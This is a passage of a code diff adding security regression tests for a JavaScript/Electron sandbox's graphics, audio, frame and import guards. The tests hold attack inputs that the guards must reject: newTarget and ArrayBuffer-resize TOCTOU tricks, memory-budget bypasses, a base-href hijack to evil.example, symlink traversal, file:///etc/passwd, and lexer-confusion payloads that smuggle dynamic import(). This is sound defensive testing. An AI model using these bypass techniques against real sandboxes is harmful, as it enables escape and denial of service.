+      gl.bindFramebuffer(0x8d40, fb2);
+      mvExt.framebufferTextureMultisampleMultiviewOVR(0x8d40, 0x8ce0, t2, 0, 8, 0, 2);
+      gl.bindTexture(0x8c1a, t2);
+      assert.throws(() => {
+        // 16 MiB * 8x = 128 MiB > 64 MiB per-buffer cap
+        gl.texStorage3D(0x8c1a, 1, 0x8058, 1024, 1024, 4);
+      }, /implicit multiview MSAA allocation|per-buffer limit/i);
+      // Smaller 4 MiB allocation (4 MiB * 8x = 32 MiB <= 64 MiB) succeeds and bills both tex + MSAA.
+      const beforeT2 = webglBudget.liveBytes();
+      gl.texStorage3D(0x8c1a, 1, 0x8058, 512, 512, 4); // 4 MiB
+      assert.equal(webglBudget.liveBytes() - beforeT2, 4 * 1024 * 1024 + 32 * 1024 * 1024);
+      gl.deleteFramebuffer(fb2);
+      assert.equal(webglBudget.liveBytes() - beforeT2, 4 * 1024 * 1024);
+
+      // 1c. samples=1 rounds up to driver minimum 4x MSAA and must bill 4x (not 0).
+      const t3 = { id: "t3" };
+      const fb3 = { id: "fb3" };
+      gl.bindTexture(0x8c1a, t3);
+      gl.texStorage3D(0x8c1a, 1, 0x8058, 1024, 1024, 2); // 8 MiB
+      const before1c = webglBudget.liveBytes();
+      gl.bindFramebuffer(0x8d40, fb3);
+      mvExt.framebufferTextureMultisampleMultiviewOVR(0x8d40, 0x8ce0, t3, 0, 1, 0, 2);
+      assert.equal(webglBudget.liveBytes() - before1c, 32 * 1024 * 1024, "samples=1 must bill minimum 4x implicit MSAA");
+      gl.deleteFramebuffer(fb3);
+      assert.equal(webglBudget.liveBytes(), before1c);
+
+      // 1c-2. Post-attach driver sample round-up exceeding MAX_WEBGL_SINGLE_ALLOC_BYTES detaches
+      //       (or retains FBO tracking if detach fails) instead of leaking unaccounted MSAA VRAM.
+      const fbOver = { id: "fbOver" };
+      gl.bindFramebuffer(0x8d40, fbOver);
+      forceReportedSamples = 16;
+      const beforeOver = webglBudget.liveBytes();
+      assert.throws(() => {
+        mvExt.framebufferTextureMultisampleMultiviewOVR(0x8d40, 0x8ce0, t3, 0, 4, 0, 2);
+      }, /actual MSAA allocation.*exceeds per-buffer limit/i);
+      assert.equal(fboAttachments.get(fbOver)?.get(0x8ce0), undefined, "over-limit driver round-up must be detached");
+      assert.equal(webglBudget.liveBytes(), beforeOver, "detached over-limit attachment must leave budget clean");
+      forceReportedSamples = 0;
+      gl.deleteFramebuffer(fbOver);
+
+      // 1d. CappedImageData Reflect.construct newTarget.prototype getter RAB TOCTOU must be blocked.
+      const rab = new ArrayBuffer(4, { maxByteLength: 4 * 65536 });
+      const view = new Uint8ClampedArray(rab);
+      const nt = Object.defineProperty((function () {}).bind(null), "prototype", {
+        get() {
+          rab.resize(4 * 65536);
+          return globalThis.ImageData.prototype;
+        },
+      });
+      assert.throws(() => {
+        Reflect.construct(globalThis.ImageData, [view, 1], nt);
+      }, /height must not exceed/i);
+      assert.equal(graphicsBudget.liveBytes(), 0);
+      console.log("OK");
+    `;
+    const res = spawnSync(process.execPath, ["--input-type=module", "-e", script], { encoding: "utf8" });
+    assert.equal(res.status, 0, `Pass 64 graphics subprocess failed: ${res.stderr}`);
+    assert.equal(res.stdout.trim(), "OK");
+  }
+
+  // 2. <meta> / <base> blocked across frame-sandbox.ts & cli/browser.ts + global define writable:false lock-in.
+  {
+    const frameModUrl = pathToFileURL(resolve(process.cwd(), "shared/frame-sandbox.ts")).href;
+    const script = `
+      import assert from "node:assert/strict";
+      import {
+        BLOCKED_SANDBOX_TAGS,
+        BLOCKED_SANDBOX_INSERTION_TAGS,
+        installGlobalDefineGuard,
+        installScopedEventListeners,
+        installUntrustedFrameSandbox,
+      } from ${JSON.stringify(frameModUrl)};
+
+      assert.equal(BLOCKED_SANDBOX_TAGS.has("meta"), true);
+      assert.equal(BLOCKED_SANDBOX_TAGS.has("base"), true);
+      assert.equal(BLOCKED_SANDBOX_INSERTION_TAGS.has("meta"), true);
+      assert.equal(BLOCKED_SANDBOX_INSERTION_TAGS.has("base"), true);
+
+      // Mock HTMLMetaElement / HTMLBaseElement / Document to verify setter locks and pruning.
+      let metaRemoved = false;
+      const existingMeta = { parentNode: { removeChild(n) { if (n === existingMeta) metaRemoved = true; } } };
+      class FakeMeta {
+        get httpEquiv() { return ""; }
+        set httpEquiv(_v) {}
+        get content() { return ""; }
+        set content(_v) {}
+      }
+      class FakeBase {
+        get href() { return ""; }
+        set href(_v) {}
+      }
+      globalThis.HTMLMetaElement = FakeMeta;
+      globalThis.HTMLBaseElement = FakeBase;
+      globalThis.document = {
+        querySelectorAll(sel) { return /meta/i.test(sel) ? [existingMeta] : []; },
+      };
+      // Let Node 22's lazy undici llhttp WebAssembly initialization settle before
+      // installUntrustedFrameSandbox() deletes globalThis.WebAssembly.
+      if (typeof fetch === "function") {
+        try { await fetch("http://127.0.0.1:1", { signal: AbortSignal.timeout(50) }); } catch {}
+      }
+      await new Promise((r) => setTimeout(r, 50));
+      installUntrustedFrameSandbox({ label: "test-frame" });
+      assert.equal(metaRemoved, true, "existing <meta> must be pruned on sandbox install");
+      assert.throws(() => { new FakeMeta().httpEquiv = "Content-Security-Policy"; }, /disabled/i);
+      assert.throws(() => { new FakeMeta().content = "script-src 'none'"; }, /disabled/i);
+      assert.throws(() => { new FakeBase().href = "https://evil.example/"; }, /disabled/i);
+
+      // installGlobalDefineGuard must reject making an existing non-configurable writable global non-writable.
+      const fakeGlobal = {};
+      Object.defineProperty(fakeGlobal, "writableNonConfig", {
+        value: "safe",
+        writable: true,
+        configurable: false,
+        enumerable: true,
+      });
+      const guard = installGlobalDefineGuard({ target: fakeGlobal, label: "test-frame" });
+      guard.enable();
+      assert.throws(() => {
+        Object.defineProperty(fakeGlobal, "writableNonConfig", { value: "poison", writable: false });
+      }, /non-configurable/i);
+      assert.equal(Object.getOwnPropertyDescriptor(fakeGlobal, "writableNonConfig").writable, true);
+
+      // resetEpoch clears V8 legacy RegExp static accessors ($1, input, lastMatch).
+      const scoped = installScopedEventListeners({ target: fakeGlobal, label: "test-frame" });
+      /(SECRET_TOKEN)/.exec("SECRET_TOKEN");
+      assert.equal(RegExp.$1, "SECRET_TOKEN");
+      scoped.resetEpoch();
+      assert.equal(RegExp.$1, "", "RegExp.$1 must be cleared on resetEpoch()");
+      assert.equal(RegExp.input, "", "RegExp.input must be cleared on resetEpoch()");
+      console.log("OK");
+    `;
+    const res = spawnSync(process.execPath, ["--input-type=module", "-e", script], { encoding: "utf8" });
+    assert.equal(res.status, 0, `Pass 64 frame-sandbox subprocess failed: ${res.stderr}`);
+    assert.equal(res.stdout.trim(), "OK");
+
+    const browserSrc = readFileSync(resolve(process.cwd(), "cli/browser.ts"), "utf8");
+    assert.match(browserSrc, /BLOCKED_TAGS = new Set\(\[[^\]]*"meta"[^\]]*"base"/);
+    assert.match(browserSrc, /HTMLMetaElement\.prototype,\s*"httpEquiv"/);
+    assert.match(browserSrc, /HTMLBaseElement\.prototype,\s*"href"/);
+  }
+
+  // 3. Electron ensurePrivateDirNoFollow (ancestor symlinks + trailing / and /.),
+  //    writePrivateFileAtomicNoFollow, and normalizeSafeExternalUrl.
+  {
+    const { ensurePrivateDirNoFollow, writePrivateFileAtomicNoFollow, normalizeSafeExternalUrl } = await import(
+      "../../electron/ipc-guard.ts"
+    );
+    const base = mkdtempSync(join(tmpdir(), "omnisynth-p64-privdir-"));
+    try {
+      const realTarget = join(base, "real-target");
+      mkdirSync(realTarget, { mode: 0o755 });
+      const linkAnc = join(base, "link-anc");
+      symlinkSync(realTarget, linkAnc);
+
+      // Ancestor symlink must be refused before creating subdirectories.
+      assert.throws(() => ensurePrivateDirNoFollow(join(linkAnc, "sub")), /Refusing symlink/i);
+      assert.equal(existsSync(join(realTarget, "sub")), false);
+
+      // Trailing `/` and `/.` on a symlinked directory must be refused without chmodding target.
+      assert.throws(() => ensurePrivateDirNoFollow(`${linkAnc}/`), /Refusing symlink/i);
+      assert.throws(() => ensurePrivateDirNoFollow(`${linkAnc}/.`), /Refusing symlink/i);
+      assert.equal(statSync(realTarget).mode & 0o777, 0o755);
+
+      // writePrivateFileAtomicNoFollow refuses symlink ancestors and writes 0600 files in 0700 dirs.
+      assert.throws(() => writePrivateFileAtomicNoFollow(join(linkAnc, "bridge.json"), "{}"), /Refusing symlink/i);
+      const validFile = join(base, "safe-dir", "secrets.json");
+      writePrivateFileAtomicNoFollow(validFile, '{"ok":true}');
+      assert.equal(readFileSync(validFile, "utf8"), '{"ok":true}');
+      assert.equal(statSync(join(base, "safe-dir")).mode & 0o777, 0o700);
+      assert.equal(statSync(validFile).mode & 0o777, 0o600);
+    } finally {
+      rmSync(base, { recursive: true, force: true });
+    }
+
+    assert.equal(normalizeSafeExternalUrl("  https://example.com/path\t\n"), "https://example.com/path");
+    assert.equal(normalizeSafeExternalUrl("https://user:pass@example.com/"), null);
+    assert.equal(normalizeSafeExternalUrl("file:///etc/passwd"), null);
+  }
+});
+
+test("Pass 65: blocks PannerNode newTarget HRTF re-entrancy, OCULUS_multiview DEPTH_STENCIL_ATTACHMENT detach bypass, and Canvas2D clip()+beginPath() SkPath leak", () => {
+  const audioUrl = pathToFileURL(resolve(process.cwd(), "shared", "audio-budget.ts")).href;
+  const graphicsUrl = pathToFileURL(resolve(process.cwd(), "shared", "graphics-budget.ts")).href;
+
+  // 1. PannerNode newTarget.prototype re-entrancy must not reset hrtfSampleRates or refund HRTF_DATABASE_SAMPLES.
+  {
+    const script = `
+      import assert from "node:assert/strict";
+      class FakeBaseAudioContext {
+        constructor(sr) { this._sr = sr; }
+        get sampleRate() { return this._sr; }
+      }
+      class FakePannerNode {
+        constructor(_ctx, opts = {}) { this._pm = opts?.panningModel ?? "equalpower"; }
+        get panningModel() { return this._pm; }
+        set panningModel(v) { if (v === "equalpower" || v === "HRTF") this._pm = v; }
+      }
+      globalThis.BaseAudioContext = FakeBaseAudioContext;
+      globalThis.PannerNode = FakePannerNode;
+      const { installAudioAllocationGuards, HRTF_DATABASE_SAMPLES } = await import(${JSON.stringify(audioUrl)});
+      const budget = installAudioAllocationGuards({ maxHrtfSampleRates: 4, maxSamples: 32_000_000 });
+      const nodes = [];
+      for (let i = 0; i < 10; i++) {
+        const ctx = new FakeBaseAudioContext(44100 + i);
+        const nt = (function () {}).bind(null);
+        Object.defineProperty(nt, "prototype", {
+          get() {
+            nodes.push(new PannerNode(ctx, { panningModel: "HRTF" }));
+            throw new Error("abort-outer");
+          },
+        });
+        try {
+          Reflect.construct(PannerNode, [ctx, { panningModel: "HRTF" }], nt);
+        } catch {}
+      }
+      assert.equal(nodes.length, 4, "must cap distinct HRTF sample rates at maxHrtfSampleRates=4 despite re-entrant newTarget");
+      assert.ok(budget.liveSamples() >= 4 * HRTF_DATABASE_SAMPLES, "HRTF_DATABASE_SAMPLES must remain billed for all 4 rates");
+      // Switching all created panners to equalpower must keep the process-wide HRTF database samples billed.
+      for (const n of nodes) n.panningModel = "equalpower";
+      assert.equal(budget.liveSamples(), 4 * HRTF_DATABASE_SAMPLES);
+      // Custom subclass prototype via legitimate newTarget must still be applied.
+      const subProto = Object.create(PannerNode.prototype);
+      const subTarget = (function () {}).bind(null);
+      Object.defineProperty(subTarget, "prototype", { value: subProto });
+      const subNode = Reflect.construct(PannerNode, [new FakeBaseAudioContext(44100), { panningModel: "HRTF" }], subTarget);
+      assert.equal(Object.getPrototypeOf(subNode), subProto);
+      console.log("PANNER_REENTRANT_OK");
+    `;
+    const run = spawnSync(process.execPath, ["--input-type=module", "-e", script], { encoding: "utf8", timeout: 15000 });
+    assert.equal(run.status, 0, `Pass 65 PannerNode subprocess failed:\n${run.stderr}`);
+    assert.equal(run.stdout.trim(), "PANNER_REENTRANT_OK");
+  }
+
+  // 2. OCULUS_multiview DEPTH_STENCIL_ATTACHMENT retains MSAA billing until BOTH DEPTH and STENCIL are detached,
+  //    and Canvas2D/OffscreenCanvas2D clip()+beginPath() cannot bypass path segment / memory budgets.
+  {
+    const script = `
+      import assert from "node:assert/strict";
+      const DEPTH_ATTACHMENT = 0x8d00;
+      const STENCIL_ATTACHMENT = 0x8d20;
+      const DEPTH_STENCIL_ATTACHMENT = 0x821a;
+      const FRAMEBUFFER = 0x8d40;
+      const TEXTURE_2D_ARRAY = 0x8c1a;
+      const DEPTH24_STENCIL8 = 0x88f0;
+      const FRAMEBUFFER_BINDING = 0x8ca6;
+      const TEXTURE_BINDING_2D_ARRAY = 0x8c1d;
+      const FRAMEBUFFER_ATTACHMENT_OBJECT_TYPE = 0x8cd0;
+      const FRAMEBUFFER_ATTACHMENT_OBJECT_NAME = 0x8cd1;
+      const FRAMEBUFFER_ATTACHMENT_TEXTURE_SAMPLES_EXT = 0x8d6c;
+      const GL_TEXTURE = 0x1702;
+
+      class FakeWebGL2 {
+        constructor() {
+          this._fb = null;
+          this._tex2dArr = null;
+          this._fbAtt = new Map();
+        }
+        createFramebuffer() { const fb = { kind: "fb" }; this._fbAtt.set(fb, new Map()); return fb; }
+        deleteFramebuffer(fb) { this._fbAtt.delete(fb); if (this._fb === fb) this._fb = null; }
+        bindFramebuffer(_t, fb) { this._fb = fb; }
+        createTexture() { return { kind: "tex" }; }
+        deleteTexture() {}
+        bindTexture(t, tex) { if (t === TEXTURE_2D_ARRAY) this._tex2dArr = tex; }
+        texStorage3D() {}
+        framebufferTexture2D(_t, att, _tt, tex) {
+          const m = this._fbAtt.get(this._fb);
+          if (!m) return;
+          if (att === DEPTH_STENCIL_ATTACHMENT) {
+            m.set(DEPTH_ATTACHMENT, { tex, samples: 0 });
+            m.set(STENCIL_ATTACHMENT, { tex, samples: 0 });
+          } else {
+            m.set(att, { tex, samples: 0 });
+          }
+        }
+        getParameter(p) {
+          if (p === FRAMEBUFFER_BINDING) return this._fb;
+          if (p === TEXTURE_BINDING_2D_ARRAY) return this._tex2dArr;
+          return null;
+        }
+        getFramebufferAttachmentParameter(_t, att, pname) {
+          const m = this._fbAtt.get(this._fb);
+          const rec = m?.get(att);
+          if (pname === FRAMEBUFFER_ATTACHMENT_OBJECT_TYPE) return rec?.tex ? GL_TEXTURE : 0;
+          if (pname === FRAMEBUFFER_ATTACHMENT_OBJECT_NAME) return rec?.tex ?? null;
+          if (pname === FRAMEBUFFER_ATTACHMENT_TEXTURE_SAMPLES_EXT) return rec?.samples ?? 0;
+          return 0;
+        }
+        getExtension(name) {
+          if (name !== "OCULUS_multiview") return null;
+          const gl = this;
+          return {
+            framebufferTextureMultisampleMultiviewOVR(_t, att, tex, _lvl, samples, _base, _views) {
+              const m = gl._fbAtt.get(gl._fb);
+              if (!m) return;
+              const eff = tex && samples > 0 ? Math.max(samples, 4) : 0;
+              if (att === DEPTH_STENCIL_ATTACHMENT) {
+                m.set(DEPTH_ATTACHMENT, { tex, samples: eff });
+                m.set(STENCIL_ATTACHMENT, { tex, samples: eff });
+              } else {
+                m.set(att, { tex, samples: eff });
+              }
+            },
+          };
+        }
+      }
+
+      class FakePath2D {
+        roundRect() {}
+        addPath() {}
+      }
+      class FakeCanvas2D {
+        beginPath() {}
+        roundRect() {}
+        clip() {}
+        save() {}
+        restore() {}
+        reset() {}
+      }
+      class FakeCanvas {
+        constructor(w = 1, h = 1) { this._w = w; this._h = h; this._ctx = null; }
+        get width() { return this._w; }
+        set width(v) { this._w = v; }
+        get height() { return this._h; }
+        set height(v) { this._h = v; }
+        getContext(id) { if (id === "2d") { this._ctx ??= new FakeCanvas2D(); return this._ctx; } return null; }
+      }
+
+      globalThis.WebGL2RenderingContext = FakeWebGL2;
+      globalThis.Path2D = FakePath2D;
+      globalThis.CanvasRenderingContext2D = FakeCanvas2D;
+      globalThis.OffscreenCanvasRenderingContext2D = class FakeOffscreen2D extends FakeCanvas2D {};
+      globalThis.HTMLCanvasElement = FakeCanvas;
+
+      const { installGraphicsAllocationGuards } = await import(${JSON.stringify(graphicsUrl)});
+      const budgets = installGraphicsAllocationGuards({
+        maxDim: 4096,
+        maxLiveGraphicsBytes: 64 * 1024 * 1024,
+        maxLiveWebglBytes: 128 * 1024 * 1024,
+      });
+
+      // (a) OCULUS_multiview DEPTH_STENCIL_ATTACHMENT + detach DEPTH_ATTACHMENT alone.
+      const gl = new FakeWebGL2();
+      const mv = gl.getExtension("OCULUS_multiview");
+      const fb = gl.createFramebuffer();
+      gl.bindFramebuffer(FRAMEBUFFER, fb);
+      const tex = gl.createTexture();
+      gl.bindTexture(TEXTURE_2D_ARRAY, tex);
+      // 1024 * 1024 * 2 views * 4 Bpp (DEPTH24_STENCIL8) = 8 MiB base; 4x MSAA = 32 MiB implicit retainer.
+      gl.texStorage3D(TEXTURE_2D_ARRAY, 1, DEPTH24_STENCIL8, 1024, 1024, 2);
+      const baseBytes = budgets.webgl.liveBytes();
+      assert.equal(baseBytes, 8 * 1024 * 1024);
+      mv.framebufferTextureMultisampleMultiviewOVR(FRAMEBUFFER, DEPTH_STENCIL_ATTACHMENT, tex, 0, 4, 0, 2);
+      const withMsaa = budgets.webgl.liveBytes();
+      assert.equal(withMsaa, baseBytes + 32 * 1024 * 1024, "DEPTH_STENCIL_ATTACHMENT must bill shared MSAA retainer once");
+
+      // Detaching DEPTH_ATTACHMENT alone must NOT release the live multisampled STENCIL_ATTACHMENT retainer.
+      gl.framebufferTexture2D(FRAMEBUFFER, DEPTH_ATTACHMENT, 0x0de1, null, 0);
+      assert.equal(budgets.webgl.liveBytes(), withMsaa, "detaching DEPTH alone must keep shared MSAA retainer billed");
+
+      // Re-allocating tex to 32 MiB while STENCIL_ATTACHMENT is still 4x MSAA (128 MiB > 64 MiB single cap) must throw!
+      assert.throws(
+        () => gl.texStorage3D(TEXTURE_2D_ARRAY, 1, DEPTH24_STENCIL8, 2048, 2048, 2),
+        /implicit multiview MSAA allocation.*exceeds per-buffer limit/i,
+      );
+
+      // Detaching STENCIL_ATTACHMENT too releases the MSAA retainer cleanly.
+      gl.framebufferTexture2D(FRAMEBUFFER, STENCIL_ATTACHMENT, 0x0de1, null, 0);
+      assert.equal(budgets.webgl.liveBytes(), baseBytes, "detaching both DEPTH and STENCIL must release MSAA retainer");
+
+      // (b) Canvas2D clip() + beginPath() retains clipped SkPath budget until restore() / reset() / canvas resize.
+      const cv = new FakeCanvas(1, 1);
+      const ctx = cv.getContext("2d");
+      ctx.save();
+      for (let i = 0; i < 60_000; i++) ctx.roundRect(0, 0, 1, 1, 0); // 540k segments
+      ctx.clip();
+      ctx.beginPath();
+      const liveAfterBeginPath = budgets.graphics.liveBytes();
+      assert.ok(liveAfterBeginPath >= 540_000 * 24, "beginPath() must not refund clipped SkPath segments");
+      // Second 540k clip exceeds MAX_PATH2D_SEGMENTS (1,000,000) and must throw.
+      for (let i = 0; i < 60_000; i++) ctx.roundRect(0, 0, 1, 1, 0);
+      assert.throws(() => ctx.clip(), /exceeds maximum retained clip path segments/i);
+      ctx.beginPath();
+      // restore() pops the saved clip frame and releases its retained charge.
+      ctx.restore();
+      assert.equal(budgets.graphics.liveBytes(), 4, "restore() must release popped clip frame charge");
+
+      // clip(Path2D) also bills and retains across Path2D release until reset() or canvas resize.
+      const p2d = new Path2D();
+      for (let i = 0; i < 60_000; i++) p2d.roundRect(0, 0, 1, 1, 0);
+      ctx.clip(p2d);
+      assert.throws(() => ctx.clip(p2d), /exceeds maximum retained clip path segments/i);
+      const beforeReset = budgets.graphics.liveBytes();
+      ctx.reset();
+      assert.ok(budgets.graphics.liveBytes() < beforeReset, "reset() must release clipped Path2D charge");
+
+      // Canvas resize resets 2D clip state cleanly.
+      ctx.clip(p2d);
+      const beforeResize = budgets.graphics.liveBytes();
+      cv.width = 1;
+      assert.ok(budgets.graphics.liveBytes() < beforeResize, "canvas.width resize must release clipped Path2D charge");
+      console.log("MULTIVIEW_CLIP_OK");
+    `;
+    const run = spawnSync(process.execPath, ["--input-type=module", "-e", script], { encoding: "utf8", timeout: 15000 });
+    assert.equal(run.status, 0, `Pass 65 graphics subprocess failed:\n${run.stderr}`);
+    assert.equal(run.stdout.trim(), "MULTIVIEW_CLIP_OK");
+  }
+});
+
+test("Pass 66: createImageBitmap imageOrientation:'none' EXIF rotation enforcement, Canvas2D setLineDash/save/font & CanvasGradient.addColorStop bounds", () => {
+  const graphicsUrl = pathToFileURL(resolve(process.cwd(), "shared/graphics-budget.ts")).href;
+  const script = `
+    import assert from "node:assert/strict";
+
+    function crc32(buf) {
+      let c = 0xffffffff;
+      for (let i = 0; i < buf.length; i++) {
+        c ^= buf[i];
+        for (let k = 0; k < 8; k++) c = (c >>> 1) ^ (c & 1 ? 0xedb88320 : 0);
+      }
+      return (c ^ 0xffffffff) >>> 0;
+    }
+    function pngChunk(type, data) {
+      const out = new Uint8Array(12 + data.length);
+      const dv = new DataView(out.buffer);
+      dv.setUint32(0, data.length);
+      for (let i = 0; i < 4; i++) out[4 + i] = type.charCodeAt(i);
+      out.set(data, 8);
+      dv.setUint32(8 + data.length, crc32(out.subarray(4, 8 + data.length)));
+      return out;
+    }
+    // Valid 256x1 PNG with eXIf Orientation=6 (90° CW -> Chromium decodes as 1x256).
+    const ihdr = new Uint8Array(13);
+    new DataView(ihdr.buffer).setUint32(0, 256);
+    new DataView(ihdr.buffer).setUint32(4, 1);
+    ihdr[8] = 8; ihdr[9] = 2;
+    const exif = new Uint8Array(26);
+    const edv = new DataView(exif.buffer);
+    exif[0] = 0x49; exif[1] = 0x49;
+    edv.setUint16(2, 42, true);
+    edv.setUint32(4, 8, true);
+    edv.setUint16(8, 1, true);
+    edv.setUint16(10, 0x0112, true);
+    edv.setUint16(12, 3, true);
+    edv.setUint32(14, 1, true);
+    edv.setUint16(18, 6, true);
+    const sig = new Uint8Array([137, 80, 78, 71, 13, 10, 26, 10]);
+    const c1 = pngChunk("IHDR", ihdr), c2 = pngChunk("eXIf", exif), c3 = pngChunk("IEND", new Uint8Array(0));
+    const pngBytes = new Uint8Array(sig.length + c1.length + c2.length + c3.length);
+    pngBytes.set(sig, 0); pngBytes.set(c1, sig.length); pngBytes.set(c2, sig.length + c1.length); pngBytes.set(c3, sig.length + c1.length + c2.length);
+
+    const seenBitmapOpts = [];
+    class FakeImageBitmap {
+      constructor(w, h) { this.width = w; this.height = h; }
+      close() {}
+    }
+    globalThis.ImageBitmap = FakeImageBitmap;
+    globalThis.createImageBitmap = async (_src, opts) => {
+      seenBitmapOpts.push(opts ? { ...opts } : undefined);
+      return new FakeImageBitmap(opts?.resizeWidth ?? 1, opts?.resizeHeight ?? 256);
+    };
+
+    class FakeCanvasGradient {
+      constructor() { this._stops = []; }
+      addColorStop(offset, color) { this._stops.push([offset, color]); }
+    }
+    class FakeCanvas2D {
+      constructor() { this._dash = []; this._font = "10px sans-serif"; }
+      beginPath() {}
+      clip() {}
+      save() {}
+      restore() {}
+      reset() {}
+      setLineDash(segs) { this._dash = [...segs]; }
+      get font() { return this._font; }
+      set font(v) { this._font = v; }
+    }
+    class FakeCanvas {
+      constructor(w = 1, h = 1) { this._w = w; this._h = h; this._ctx = null; }
+      get width() { return this._w; }
+      set width(v) { this._w = v; }
+      get height() { return this._h; }
+      set height(v) { this._h = v; }
+      getContext(id) { if (id === "2d") { this._ctx ??= new FakeCanvas2D(); return this._ctx; } return null; }
+    }
+    globalThis.CanvasGradient = FakeCanvasGradient;
+    globalThis.CanvasRenderingContext2D = FakeCanvas2D;
+    globalThis.OffscreenCanvasRenderingContext2D = class FakeOffscreen2D extends FakeCanvas2D {};
+    globalThis.HTMLCanvasElement = FakeCanvas;
+
+    const { installGraphicsAllocationGuards } = await import(${JSON.stringify(graphicsUrl)});
+    const budgets = installGraphicsAllocationGuards({
+      maxDim: 4096,
+      maxLiveGraphicsBytes: 64 * 1024 * 1024,
+      maxLiveWebglBytes: 128 * 1024 * 1024,
+    });
+
+    // (a) createImageBitmap(blob, { imageOrientation: "none", resizeWidth: 4096 }) must respect EXIF Orientation=6
+    //     (1x256 oriented source) and clamp resizeWidth/resizeHeight to 16x4096 BEFORE invoking native createImageBitmap
+    //     (rather than forwarding unclamped resizeWidth: 4096 which would allocate 4096x1048576 = 16 GiB in Chromium).
+    const blob = new Blob([pngBytes], { type: "image/png" });
+    const clampedBm = await globalThis.createImageBitmap(blob, { imageOrientation: "none", resizeWidth: 4096 });
+    assert.equal(seenBitmapOpts.length, 1);
+    assert.equal(seenBitmapOpts[0].resizeWidth, 16, "EXIF-rotated 256x1 -> 1x256 with imageOrientation:'none' must clamp resizeWidth to 16");
+    assert.equal(seenBitmapOpts[0].resizeHeight, 4096, "EXIF-rotated 256x1 -> 1x256 with imageOrientation:'none' must set resizeHeight to 4096");
+    assert.equal(clampedBm.width, 16);
+    assert.equal(clampedBm.height, 4096);
+    clampedBm.close();
+
+    // Explicit safe resizeWidth + resizeHeight still works.
+    const okBm = await globalThis.createImageBitmap(blob, { imageOrientation: "none", resizeWidth: 64, resizeHeight: 64 });
+    assert.equal(okBm.width, 64);
+    assert.equal(seenBitmapOpts.length, 2);
+    okBm.close();
+
+    // (b) Canvas2D setLineDash segment cap + save/restore/reset budget tracking + 512 save-stack cap.
+    const cv = new FakeCanvas(1, 1);
+    const ctx = cv.getContext("2d");
+    assert.throws(
+      () => ctx.setLineDash(new Float64Array(65).fill(1)),
+      /setLineDash exceeds maximum segment count/i,
+    );
+    ctx.setLineDash([5, 3, 2]); // odd -> 6 doubles (48 bytes)
+    const afterDash = budgets.graphics.liveBytes();
+    assert.ok(afterDash > 4, "setLineDash must charge retained dash bytes");
+    for (let i = 0; i < 511; i++) ctx.save();
+    assert.throws(() => ctx.save(), /exceeds maximum state stack depth \\(512\\)/i);
+    const atMaxStack = budgets.graphics.liveBytes();
+    assert.ok(atMaxStack > afterDash, "save() must charge stacked state + dash copies");
+    ctx.reset();
+    assert.equal(budgets.graphics.liveBytes(), 4, "reset() must release stacked state + dash bytes");
+
+    // (c) Canvas2D font size cap.
+    ctx.font = "bold 14px/1.2 sans-serif";
+    assert.equal(ctx.font, "bold 14px/1.2 sans-serif");
+    ctx.font = "italic 24pt Georgia";
+    assert.equal(ctx.font, "italic 24pt Georgia");
+    assert.throws(() => { ctx.font = "100000px sans-serif"; }, /font size.*exceeds maximum/i);
+    assert.throws(() => { ctx.font = "50em sans-serif"; }, /font relative size.*not allowed/i);
+    assert.throws(() => { ctx.font = "32em sans-serif"; }, /font relative size.*not allowed/i);
+    assert.throws(() => { ctx.font = "32rem sans-serif"; }, /font relative size.*not allowed/i);
+    assert.throws(() => { ctx.font = "3200% sans-serif"; }, /font relative size.*not allowed/i);
+    assert.throws(() => { ctx.font = "larger sans-serif"; }, /font relative size keyword.*not allowed/i);
+    assert.throws(() => { ctx.font = "inherit"; }, /font relative size keyword.*not allowed/i);
+    assert.throws(() => { ctx.font = "calc(1000px) sans-serif"; }, /dynamic CSS/i);
+
+    // (d) CanvasGradient.prototype.addColorStop stop count cap.
+    const grad = new FakeCanvasGradient();
+    for (let i = 0; i < 256; i++) grad.addColorStop(i / 255, "#000");
+    assert.throws(() => grad.addColorStop(1, "#fff"), /addColorStop exceeds maximum stop count/i);
+
+    console.log("PASS66_GRAPHICS_OK");
+  `;
+  const run = spawnSync(process.execPath, ["--input-type=module", "-e", script], { encoding: "utf8", timeout: 15000 });
+  assert.equal(run.status, 0, `Pass 66 graphics subprocess failed:\n${run.stderr}`);
+  assert.equal(run.stdout.trim(), "PASS66_GRAPHICS_OK");
+});
+
+test("Pass 67: dynamic import() blocks for (await/yield ... of /re/), SVG inherited marker/pattern bounds, PerformanceMark/mark/measure clone guard, live DOM collection & ancestorOrigins seals, premature br/deflate teardown, and lexical attachment dir blocking", async () => {
+  const { assertNoDynamicImport } = await import("../../shared/worklet-guard.ts");
+  // 1. Dynamic import() lexer: all for (await/yield ... of /re/) forms + reverse async/generator division forms.
+  const lexerPayloads = [
+    `"use strict"; function f(){ let await; for (await of /"/.test("x")?[1]:[]) return import("data:text/javascript,export const x=1"); // " )\n}`,
+    `"use strict"; function f(){ for (let await of /"/.test("x")?[1]:[]) return import("data:text/javascript,export const x=1"); // " )\n}`,
+    `"use strict"; function f(){ for (const await of /"/.test("x")?[1]:[]) return import("data:text/javascript,export const x=1"); // " )\n}`,
+    `"use strict"; function f(){ const await = {}; for (await.x of /"/.test("x")?[1]:[]) return import("data:text/javascript,export const x=1"); // " )\n}`,
+    `"use strict"; function f(){ const await = []; for (await[0] of /"/.test("x")?[1]:[]) return import("data:text/javascript,export const x=1"); // " )\n}`,
+    `function f(){ var yield; for (yield of /"/.test("x")?[1]:[]) return import("data:text/javascript,export const x=1"); // " )\n}`,
+    `function f(){ for (let yield of /"/.test("x")?[1]:[]) return import("data:text/javascript,export const x=1"); // " )\n}`,
+    `function f(){ const yield = {}; for (yield.x of /"/.test("x")?[1]:[]) return import("data:text/javascript,export const x=1"); // " )\n}`,
+    `async function f(of){ for (await of / 1; false;) {} import("data:text/javascript,export const x=1") / 1; }`,
+    `function* g(of){ for (yield of / 1; false;) {} import("data:text/javascript,export const x=1") / 1; }`,
+  ];
+  for (const payload of lexerPayloads) {
+    assert.throws(() => assertNoDynamicImport(payload, "Pass 67"), /Dynamic import\(\)/i, `must block: ${payload.slice(0, 60)}`);
+  }
+  assert.doesNotThrow(() =>
+    assertNoDynamicImport(`function f(){ let await; for (await of /a/g.exec("a") || []) console.log(await); }`, "Pass 67"),
+  );
+
+  // 2. SVG inherited presentation attributes (<g marker-mid>, <g marker-start>, <g fill>) and <use> inheritance.
+  const segs = " h1 h-1".repeat(200);
+  assert.equal(
+    inspectSvgPayload(
+      Buffer.from(
